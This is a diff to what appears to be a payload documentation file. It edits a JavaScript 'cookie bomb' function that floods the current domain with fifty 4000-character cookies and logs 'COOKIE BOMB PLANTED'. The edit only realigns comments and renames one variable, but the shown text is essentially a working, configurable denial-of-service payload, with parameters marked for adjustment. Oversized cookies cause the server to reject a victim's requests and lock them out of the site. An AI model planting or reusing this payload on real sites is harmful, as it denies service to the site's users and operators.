@@ -18,13 +18,13 @@ Typical use case scenarios:
 
 ```
 function cookieBomb() {
-  const cookieCount = 50;           // ADJUST, IF REQUIRED
-  const cookieLength = 4000;        // ADJUST, IF REQUIRED
-  const cookiePath = '/';           // ADJUST, IF REQUIRED
+  const cookieCount = 50;            // ADJUST, IF REQUIRED
+  const cookieLength = 4000;         // ADJUST, IF REQUIRED
+  const cookiePath = '/';            // ADJUST, IF REQUIRED
   const cookieDomain = window.document.domain;   // ADJUST, IF REQUIRED
-  const cookieExpiryMinutes = 10;   // ADJUST, IF REQUIRED
-  const cookieName = 'cookie';      // ADJUST, IF REQUIRED
-  let cookiePostfix = '';           // ADJUST, IF REQUIRED
+  const cookieExpiryMinutes = 10;    // ADJUST, IF REQUIRED
+  const cookieNameBase = 'cookie';   // ADJUST, IF REQUIRED
+  let cookiePostfix = '';            // ADJUST, IF REQUIRED
   if (location.protocol == 'https:') {
     cookiePostfix += ' Secure;';
   }
@@ -38,7 +38,7 @@ function cookieBomb() {
       setCookie(inputCookieName + index, cookieValue, inputCookiePath, inputCookieDomain, inputCookieExpiryMinutes, inputCookiePostfix);
     }
   }
-  setCookieBomb(cookieName, cookieCount, cookieLength, cookiePath, cookieDomain, cookieExpiryMinutes, cookiePostfix);
+  setCookieBomb(cookieNameBase, cookieCount, cookieLength, cookiePath, cookieDomain, cookieExpiryMinutes, cookiePostfix);
   displayLogMsg('COOKIE BOMB PLANTED');
 }
 ```
